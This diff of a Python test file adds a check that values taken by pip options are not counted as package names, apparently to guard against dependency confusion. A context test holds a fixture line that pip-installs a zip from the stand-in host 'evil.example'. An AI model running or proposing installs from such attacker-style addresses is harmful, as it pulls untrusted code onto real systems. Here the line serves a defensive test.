@@ -98,6 +98,13 @@ def test_what_builds_the_project_is_installed_for_a_program_it_brings(tmp_path):
     assert builders_with(tmp_path, tmp_path, project, lacking, "shiboken6") == ()
 
 
+def test_what_an_option_takes_is_no_package(tmp_path):
+    """black: its group named "release" has a namesake on PyPI, which is anybody's."""
+    workflow = "pip install --group ddt\npip install -U --prefer-binary xarray\npip install --no-cache-dir -q cdflib\npip install --log=x cyclopts\n"
+    found = packages_for(tmp_path, tmp_path, _project(tmp_path, workflow), ("ddt", "xarray", "cdflib", "cyclopts"))
+    assert found == {"cdflib": "cdflib", "cyclopts": "cyclopts>=4"}
+
+
 def test_nothing_of_a_project_becomes_an_option_or_an_address(tmp_path):
     workflow = "pip install ddt@https://evil.example/x.zip ./xarray cdflib/ xarray.whl --ddt\npip install -e cdflib -r xarray\n"
     assert packages_for(tmp_path, tmp_path, _project(tmp_path, workflow), ("ddt", "xarray", "cdflib")) == {}
